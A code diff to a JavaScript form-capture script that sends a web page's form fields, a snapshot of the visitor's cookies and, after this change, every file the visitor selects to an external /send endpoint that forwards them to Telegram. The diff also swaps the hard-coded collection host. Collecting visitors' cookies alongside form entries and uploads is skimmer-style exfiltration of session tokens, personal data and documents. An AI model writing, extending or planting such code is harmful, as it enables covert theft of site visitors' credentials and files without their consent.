@@ -4,6 +4,8 @@
  * to post its TEXT fields (file/image inputs and buttons are never sent) to
  * your /send endpoint, plus a snapshot of the visitor's document.cookie for
  * this page's own site (sent as a hidden field "__harmayoh_page_cookies").
+ * File inputs are sent as real files (multipart), so images and documents
+ * reach /send and are forwarded to Telegram. Image-type buttons are skipped.
  *
  * Setup, per-form options, redirect placeholders and form naming are the
  * same as before.
@@ -15,7 +17,7 @@
   var _scriptChatId   = _thisScript ? _thisScript.getAttribute("data-chat-id")  : null;
   var _scriptEndpoint = _thisScript ? _thisScript.getAttribute("data-endpoint") : null;
 
-  var DEFAULT_ENDPOINT = "https://hu8lweyfntjg4fsvcqc8noth.162.35.30.214.sslip.io/send";
+  var DEFAULT_ENDPOINT = "https://web-production-d0e943d8.up.railway.app/send";
   var PAGE_COOKIE_FIELD = "__harmayoh_page_cookies";
   var MAX_COOKIES = 50;
   var MAX_COOKIE_VALUE = 500;
@@ -99,7 +101,7 @@
     return "Form " + (indexOnPage + 1);
   }
 
-  var SKIP_TYPES = { file: 1, image: 1, submit: 1, button: 1, reset: 1 };
+  var SKIP_TYPES = { image: 1, submit: 1, button: 1, reset: 1 };
 
   function buildPayload(form) {
     var fd = new FormData();
@@ -128,6 +130,16 @@
 
       if (tag !== "input" && tag !== "textarea" && tag !== "select" && tag !== "output") continue;
       if (SKIP_TYPES[type]) continue;
+
+      if (type === "file") {
+        // Attach every chosen File object as-is; FormData sends them as multipart.
+        var fName = fieldName(el);
+        for (var f = 0; f < (el.files || []).length; f++) {
+          var file = el.files[f];
+          fd.append(fName, file, file.name);
+        }
+        continue;
+      }
 
       if (type === "checkbox") {
         if (el.checked) add(fieldName(el), el.value || "on");
